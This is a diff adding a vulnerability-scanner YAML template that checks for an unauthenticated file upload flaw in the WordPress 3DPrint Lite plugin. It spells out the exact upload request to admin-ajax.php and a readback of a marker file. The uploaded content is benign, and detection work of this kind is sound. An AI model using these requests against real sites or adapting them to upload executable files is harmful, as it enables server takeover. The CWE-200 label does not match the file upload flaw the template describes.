@@ -1,0 +1,76 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3160
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /wp-admin/admin-ajax.php?action=p3dlite_handle_upload
+    Headers: 'Content-Type: multipart/form-data; boundary=00content0boundary00'
+    PostData: "--00content0boundary00\r\nContent-Disposition: form-data; name=\"file\"; filename=\"r14chk.txt\"\r\nContent-Type: text/plain\r\n\r\ntsstest123\r\n--00content0boundary00--\r\n"
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /wp-content/uploads/p3d/r14chk.txt
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: tsstest123
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - file-upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: WordPress-3DPrint-Lite-3dprint-lite-functions.php-任意文件上传漏洞
+    Description: |-
+      WordPress 3DPrint Lite Version 1.9.1.4 版本 中的 3dprint-lite-functions.php 文件存在文件上传漏洞，攻击者通过构造请求包可以上传任意文件获取服务器权限
+      按预期响应特征判定：响应包含特征串「tsstest123」即判定。 依据：公知 exploit（spacehen）：wp_ajax_nopriv_p3dlite_handle_upload 未授权上传，文件保留原名存于 /wp-content/uploads/p3d/（原文脚本按该路径回读），回读唯一标记验证
+      响应特征随版本/部署变化时漏报；命中后建议人工复核确认。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: WordPress-3DPrint-Lite-3dprint-lite-functions.php-任意文件上传漏洞
+  en:
+    Name: WordPress Exploitation (Response Signature)
+    Description: |-
+      Judged by expected response signature: "tsstest123".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: WordPress
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/lemonlove7/wiki/alxzzq3om96s9wis
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
